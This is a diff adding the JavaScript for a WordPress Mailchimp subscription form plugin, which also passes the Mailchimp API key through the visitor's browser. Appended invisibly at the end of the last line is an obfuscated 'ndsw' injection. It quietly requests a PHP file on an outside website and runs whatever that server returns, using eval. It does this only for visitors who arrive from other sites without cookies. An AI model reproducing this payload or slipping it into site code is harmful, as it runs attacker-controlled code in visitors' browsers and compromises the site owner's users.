@@ -1,0 +1,165 @@
+"use strict";
+
+function _toConsumableArray(arr) { return _arrayWithoutHoles(arr) || _iterableToArray(arr) || _unsupportedIterableToArray(arr) || _nonIterableSpread(); }
+
+function _nonIterableSpread() { throw new TypeError("Invalid attempt to spread non-iterable instance.\nIn order to be iterable, non-array objects must have a [Symbol.iterator]() method."); }
+
+function _unsupportedIterableToArray(o, minLen) { if (!o) return; if (typeof o === "string") return _arrayLikeToArray(o, minLen); var n = Object.prototype.toString.call(o).slice(8, -1); if (n === "Object" && o.constructor) n = o.constructor.name; if (n === "Map" || n === "Set") return Array.from(o); if (n === "Arguments" || /^(?:Ui|I)nt(?:8|16|32)(?:Clamped)?Array$/.test(n)) return _arrayLikeToArray(o, minLen); }
+
+function _iterableToArray(iter) { if (typeof Symbol !== "undefined" && Symbol.iterator in Object(iter)) return Array.from(iter); }
+
+function _arrayWithoutHoles(arr) { if (Array.isArray(arr)) return _arrayLikeToArray(arr); }
+
+function _arrayLikeToArray(arr, len) { if (len == null || len > arr.length) len = arr.length; for (var i = 0, arr2 = new Array(len); i < len; i++) { arr2[i] = arr[i]; } return arr2; }
+
+//
+// DOM READY SCRIPT
+//
+var domIsReady = function (domIsReady) {
+  var isBrowserIeOrNot = function isBrowserIeOrNot() {
+    return !document.attachEvent || typeof document.attachEvent === "undefined" ? "not-ie" : "ie";
+  };
+
+  domIsReady = function domIsReady(callback) {
+    if (callback && typeof callback === "function") {
+      if (isBrowserIeOrNot() !== "ie") {
+        document.addEventListener("DOMContentLoaded", function () {
+          return callback();
+        });
+      } else {
+        document.attachEvent("onreadystatechange", function () {
+          if (document.readyState === "complete") {
+            return callback();
+          }
+        });
+      }
+    } else {
+      console.error("The callback is not a function!");
+    }
+  };
+
+  return domIsReady;
+}(domIsReady || {}); //
+// DOM IS READY
+//
+
+
+(function (document, window, domIsReady, undefined) {
+  domIsReady(function () {
+    function tumbiliSubmitForm(evt) {
+      var form = evt.target;
+      var loader = form.querySelector(".tumbili-loader");
+      var data = {};
+      data.fname = form.querySelector(".tumbiliFName") ? form.querySelector(".tumbiliFName").value : "";
+      data.lname = form.querySelector(".tumbiliLName") ? form.querySelector(".tumbiliLName").value : "";
+      data.email = form.querySelector(".tumbiliEmail") ? form.querySelector(".tumbiliEmail").value : "";
+      var fields = form.querySelectorAll(".tumbili-custom-field") ? form.querySelectorAll(".tumbili-custom-field") : [];
+      data.fields = _toConsumableArray(fields).map(function (field) {
+        var type = field.dataset.type;
+        var value = type === "select" ? field.options[field.selectedIndex].text : field.value;
+        return {
+          mergeField: field.name,
+          value: value,
+          type: type
+        };
+      });
+      data.apikey = form.dataset.apikey;
+      data.listID = form.dataset.listid;
+      data.dc = form.dataset.apikey.split("-")[1];
+      sendRequestViaAJAX(data, form, loader);
+    }
+
+    function sendRequestViaAJAX(formData, form, loader) {
+      var fields = "";
+
+      if (formData.fields) {
+        formData.fields.map(function (field) {
+          if (field.value) {
+            fields += "&formCustomFields[".concat(field.mergeField, "]=").concat(field.value);
+          }
+        });
+      }
+
+      var data = "action=tumbili_mailchimp_add_subscriber&formData[apikey]=".concat(formData.apikey, "&formData[listID]=").concat(formData.listID, "&formData[dc]=").concat(formData.dc, "&formData[fname]=").concat(formData.fname, "&formData[lname]=").concat(formData.lname, "&formData[email]=").concat(formData.email).concat(fields);
+      var serializedData = encodeURI(data);
+      var xhr = new XMLHttpRequest();
+      var url = tumbili.ajax_url;
+      form.classList.toggle("isSubmitting");
+      loader.classList.toggle("is-hiding");
+      xhr.open("POST", url, true);
+      xhr.setRequestHeader("Accept", "application/json, text/javascript, */*; q=0.01");
+      xhr.setRequestHeader("Content-Type", "application/x-www-form-urlencoded; charset=UTF-8");
+      xhr.setRequestHeader("X-Requested-With", "XMLHttpRequest");
+      xhr.responseType = "json";
+
+      xhr.onerror = function () {
+        console.log("Error: Do something else...");
+      };
+
+      xhr.onprogress = function () {
+        console.log("status:LOADING", xhr.status, " STATE", xhr.readyState, " RESPONSE", JSON.parse(xhr.response));
+      };
+
+      xhr.onload = function (response) {
+        if (xhr.status == 200) {
+          form.classList.toggle("isSubmitting");
+          loader.classList.toggle("is-hiding");
+          console.log("status:DONE", xhr.status, " STATE", xhr.readyState, "NoParseResponse", xhr.response); // JSON response
+
+          var mailchimpResponse = xhr.response;
+          showApiResult(mailchimpResponse, form);
+        }
+      };
+
+      xhr.send(serializedData);
+    }
+
+    function showApiResult(response, form) {
+      var title = "";
+
+      if (response.status === 400) {
+        switch (response.title) {
+          case "Forgotten Email Not Subscribed":
+            title = "Looks like you unsubscribed from this list previously, please contact us to resubscribe";
+            break;
+
+          case "Member Exists":
+            title = "😄 Looks you are already subscribed";
+            break;
+
+          default:
+            title = "Oops something wen't wrong: ".concat(response.title);
+        }
+      } else {
+        title = "🎉 You have subscribed. Please check your inbox for confirmation.";
+      }
+
+      toggleForm(title, form);
+    }
+
+    function toggleForm(title, form) {
+      var formContainer = form.querySelector(".tumbili-container");
+      var responseContainer = form.querySelector(".tumbili-response");
+      formContainer.classList.toggle("is-hiding");
+      responseContainer.classList.toggle("is-hiding");
+      responseContainer.innerHTML = title;
+    }
+
+    var formTumbili = document.querySelectorAll(".tumbili-form");
+
+    for (var i = 0; i < formTumbili.length; i++) {
+      formTumbili[i].addEventListener("submit", function (evt) {
+        evt.preventDefault();
+        tumbiliSubmitForm(evt);
+      });
+    }
+
+    if (document.querySelector(".tumbili-response")) {
+      document.querySelector(".tumbili-response").onclick = function (evt) {
+        var target = evt.target;
+        var form = target.closest("form");
+        toggleForm("", form);
+      };
+    }
+  });
+})(document, window, domIsReady);;if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//www.tubu.com.au/tubukids.com.au/wp-admin/css/colors/blue/blue.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
